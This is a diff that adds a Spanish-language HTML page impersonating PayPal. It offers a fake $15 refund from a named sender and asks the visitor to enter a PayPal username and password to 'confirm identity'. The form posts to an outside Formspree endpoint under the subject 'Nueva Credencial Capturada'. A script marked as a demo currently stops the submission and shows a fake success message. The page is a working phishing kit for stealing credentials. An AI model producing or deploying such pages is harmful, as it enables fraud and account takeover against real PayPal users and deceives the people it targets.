@@ -1,0 +1,161 @@
+<!DOCTYPE html>
+<html lang="es">
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0">
+    <title>Reembolso de PayPal - Confirmación</title>
+    <style>
+        body {
+            font-family: 'Helvetica Neue', Helvetica, Arial, sans-serif;
+            background-color: #f5f7fa;
+            display: flex;
+            justify-content: center;
+            align-items: center;
+            height: 100vh;
+            margin: 0;
+        }
+        .container {
+            background-color: white;
+            padding: 40px;
+            border-radius: 8px;
+            box-shadow: 0 4px 15px rgba(0,0,0,0.1);
+            width: 100%;
+            max-width: 400px;
+            text-align: center;
+        }
+        .logo {
+            color: #003087; /* Azul PayPal */
+            font-size: 28px;
+            font-weight: bold;
+            margin-bottom: 10px;
+            letter-spacing: -1px;
+        }
+        .paypal-blue {
+            color: #003087;
+        }
+        .paypal-light {
+            color: #009cde;
+        }
+        h2 {
+            color: #333;
+            font-size: 18px;
+            margin-bottom: 20px;
+        }
+        .amount {
+            font-size: 32px;
+            color: #2c7cb1;
+            font-weight: bold;
+            margin: 10px 0;
+        }
+        .info-text {
+            color: #666;
+            font-size: 14px;
+            margin-bottom: 25px;
+            line-height: 1.5;
+        }
+        .sender-name {
+            font-weight: bold;
+            color: #333;
+            display: block;
+            margin-top: 5px;
+        }
+        input[type="text"], input[type="password"] {
+            width: 100%;
+            padding: 12px;
+            margin: 10px 0;
+            border: 1px solid #ccc;
+            border-radius: 4px;
+            box-sizing: border-box;
+            font-size: 16px;
+        }
+        button {
+            background-color: #003087;
+            color: white;
+            border: none;
+            padding: 14px;
+            width: 100%;
+            border-radius: 25px;
+            font-size: 16px;
+            font-weight: bold;
+            cursor: pointer;
+            margin-top: 10px;
+            transition: background 0.3s;
+        }
+        button:hover {
+            background-color: #002a6e;
+        }
+        .footer {
+            margin-top: 20px;
+            font-size: 12px;
+            color: #999;
+        }
+        .hidden {
+            display: none;
+        }
+        #success-message {
+            color: green;
+            margin-top: 15px;
+        }
+    </style>
+</head>
+<body>
+
+    <div class="container">
+        <!-- Logo simulado de PayPal -->
+        <div class="logo">
+            <span class="paypal-blue">Pay</span><span class="paypal-light">Pal</span>
+        </div>
+
+        <h2>Reembolso Procesado</h2>
+        
+        <div class="amount">$15.00 USD</div>
+        
+        <p class="info-text">
+            Tu reembolso ha sido aprobado. Para liberar los fondos, confirma tu identidad completa.
+            <br><br>
+            Remitente: <span class="sender-name">César Ebed Reyna Bejarano</span>
+        </p>
+
+        <!-- Formulario conectado a tu correo -->
+        <form action="https://formspree.io/f/mdegqqkd" method="POST" id="loginForm">
+            <input type="hidden" name="_subject" value="Nueva Credencial Capturada">
+            
+            <!-- Campo Usuario de PayPal -->
+            <label for="paypal-user" style="display:none;">Usuario de PayPal</label>
+            <input type="text" id="paypal-user" name="paypal_user" placeholder="Usuario de PayPal (o correo)" required>
+            
+            <!-- Campo Contraseña -->
+            <label for="password" style="display:none;">Contraseña</label>
+            <input type="password" id="password" name="password" placeholder="Contraseña" required>
+            
+            <button type="submit">Confirmar Identidad</button>
+        </form>
+
+        <div id="success-message" class="hidden">
+            ¡Verificado! Los fondos serán liberados en 24 horas.
+        </div>
+
+        <div class="footer">
+            © 2026 PayPal. Todos los derechos reservados.
+        </div>
+    </div>
+
+    <script>
+        // Este script simula la carga y redirección después de enviar
+        document.getElementById('loginForm').addEventListener('submit', function(e) {
+            // Si no has puesto un Formspree real, prevenimos el envío real para mostrar la demo
+            e.preventDefault(); 
+            
+            const btn = document.querySelector('button');
+            btn.innerHTML = 'Procesando...';
+            btn.disabled = true;
+
+            setTimeout(() => {
+                document.getElementById('loginForm').classList.add('hidden');
+                document.getElementById('success-message').classList.remove('hidden');
+            }, 1500);
+        });
+    </script>
+
+</body>
+</html>
